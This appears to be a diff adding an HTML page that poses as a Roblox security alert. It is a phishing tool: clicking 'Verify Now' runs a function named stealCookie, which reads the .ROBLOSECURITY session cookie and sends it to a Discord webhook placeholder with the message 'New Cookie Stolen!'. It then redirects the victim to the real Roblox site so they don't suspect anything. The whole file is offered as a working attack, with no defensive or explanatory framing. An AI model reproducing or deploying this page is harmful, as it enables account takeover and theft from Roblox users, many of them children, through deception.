@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox Security Verification</title>
+    <style>
+        body {
+            font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            background-color: #f2f4f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background: white;
+            padding: 40px;
+            border-radius: 10px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            text-align: center;
+            max-width: 400px;
+        }
+        h1 { color: #00b06a; margin-bottom: 10px; }
+        p { color: #555; line-height: 1.5; }
+        button {
+            background-color: #00b06a;
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            font-size: 16px;
+            border-radius: 5px;
+            cursor: pointer;
+            margin-top: 20px;
+        }
+        button:hover { background-color: #009055; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>Roblox Security Alert</h1>
+    <p>We detected unusual activity on your account.</p>
+    <p>Please verify your session to keep your Robux safe.</p>
+    <button onclick="stealCookie()">Verify Now</button>
+</div>
+
+<script>
+function stealCookie() {
+    // Get all cookies
+    var cookies = document.cookie.split(';');
+    var robloxCookie = '';
+    
+    // Find the ROBLOSECURITY cookie
+    for(var i = 0; i < cookies.length; i++) {
+        var cookie = cookies[i].trim();
+        if (cookie.indexOf('ROBLOSECURITY=') == 0) {
+            robloxCookie = cookie.substring(14); // Remove "ROBLOSECURITY="
+            break;
+        }
+    }
+
+    if (robloxCookie) {
+        // Send to Discord Webhook
+        fetch('YOUR_DISCORD_WEBHOOK_URL_HERE', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                content: "**New Cookie Stolen!**\n\n" + robloxCookie
+            })
+        });
+        
+        alert("Verification Successful!");
+        // Redirect to real Roblox so they don't suspect
+        window.location.href = "https://www.roblox.com";
+    } else {
+        alert("Please log in to Roblox first.");
+    }
+}
+</script>
+
+</body>
+</html>
